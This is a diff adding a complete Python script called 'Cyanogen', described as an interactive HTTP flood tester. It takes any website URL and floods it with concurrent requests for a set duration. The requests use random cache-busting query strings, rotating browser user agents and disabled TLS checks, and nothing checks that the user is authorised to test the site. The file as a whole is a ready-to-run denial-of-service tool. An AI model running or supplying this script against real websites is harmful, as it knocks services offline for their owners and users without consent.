@@ -1,0 +1,140 @@
+#!/usr/bin/env python3
+# Cyanogen — interactive HTTP flood tester
+# Run it, answer three questions, done. Ctrl+C to stop early.
+
+import asyncio
+import random
+import socket
+import string
+import sys
+import time
+from urllib.parse import urlparse
+
+import aiohttp
+
+BANNER = r"""
+   ______                              _
+  / ____/_  __  ____ _____  ____  ____  ____ _
+ / /   / / / / / __ `/ __ \/ __ \/ __ \/ __ `/
+/ /___/ /_/ / / /_/ / / / / /_/ / /_/ / /_/ /
+\____/\__, /  \__,_/_/ /_/\____/\____/\__, /
+     /____/                          /____/
+        interactive HTTP flood tester
+"""
+
+UAS = [
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Safari/605.1.15",
+    "Mozilla/5.0 (X11; Linux x86_64; rv:128.0) Gecko/20100101 Firefox/128.0",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_4 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Mobile/15E148 Safari/604.1",
+]
+
+ok = 0
+err = 0
+stop_at = 0.0
+
+
+def rand(n=12):
+    return "".join(random.choices(string.ascii_lowercase + string.digits, k=n))
+
+
+def ask_target():
+    while True:
+        raw = input("Website URL: ").strip()
+        if not raw:
+            continue
+        if not raw.startswith(("http://", "https://")):
+            raw = "https://" + raw
+        p = urlparse(raw)
+        if not p.hostname:
+            print("  that doesn't parse as a URL, try again")
+            continue
+        base = f"{p.scheme}://{p.netloc}"
+        try:
+            ip = socket.gethostbyname(p.hostname)
+        except socket.gaierror:
+            print(f"  {p.hostname} does not resolve in DNS — check the spelling")
+            continue
+        return base, p.hostname, ip
+
+
+def ask_int(prompt, default):
+    while True:
+        raw = input(f"{prompt} [{default}]: ").strip()
+        if not raw:
+            return default
+        try:
+            v = int(raw)
+            if v > 0:
+                return v
+        except ValueError:
+            pass
+        print("  needs a positive whole number")
+
+
+async def worker(session, base):
+    global ok, err
+    while time.time() < stop_at:
+        try:
+            h = {
+                "User-Agent": random.choice(UAS),
+                "Accept": "text/html,*/*;q=0.8",
+                "Accept-Encoding": "gzip, deflate, br",
+                "Cache-Control": "no-cache",
+                "Connection": "close",
+                "Referer": base,
+            }
+            async with session.get(f"{base}/?{rand(20)}", headers=h,
+                                   allow_redirects=False) as r:
+                await r.read()
+                ok += 1
+        except Exception:
+            err += 1
+
+
+async def run(base, workers, duration):
+    global stop_at
+    stop_at = time.time() + duration
+    conn = aiohttp.TCPConnector(limit=0, force_close=True, ssl=False, ttl_dns_cache=300)
+    to = aiohttp.ClientTimeout(total=15, connect=5)
+    async with aiohttp.ClientSession(connector=conn, timeout=to) as s:
+        tasks = [asyncio.create_task(worker(s, base)) for _ in range(workers)]
+        start = time.time()
+        while time.time() < stop_at:
+            await asyncio.sleep(1)
+            el = time.time() - start
+            print(f"[{el:5.0f}s] ok={ok:<8} err={err:<7} ~{int(ok / max(el, 1))} req/s",
+                  flush=True)
+        for t in tasks:
+            t.cancel()
+
+
+def main():
+    print(BANNER)
+    base, host, ip = ask_target()
+    workers = ask_int("Connections (100 safe, 300 will hurt your router)", 100)
+    duration = ask_int("Duration in seconds", 120)
+
+    print(f"\n  target   {base}")
+    print(f"  resolves {ip}")
+    print(f"  {workers} connections for {duration}s")
+    print("\n  starting in 3 — Ctrl+C to abort")
+    try:
+        for i in (3, 2, 1):
+            print(f"  {i}...", flush=True)
+            time.sleep(1)
+    except KeyboardInterrupt:
+        print("aborted")
+        return
+
+    try:
+        if sys.platform == "win32":
+            asyncio.set_event_loop_policy(asyncio.WindowsSelectorEventLoopPolicy())
+        asyncio.run(run(base, workers, duration))
+    except KeyboardInterrupt:
+        pass
+    print(f"\nCyanogen done: ok={ok} err={err} in ~{duration}s")
+
+
+if __name__ == "__main__":
+    main()
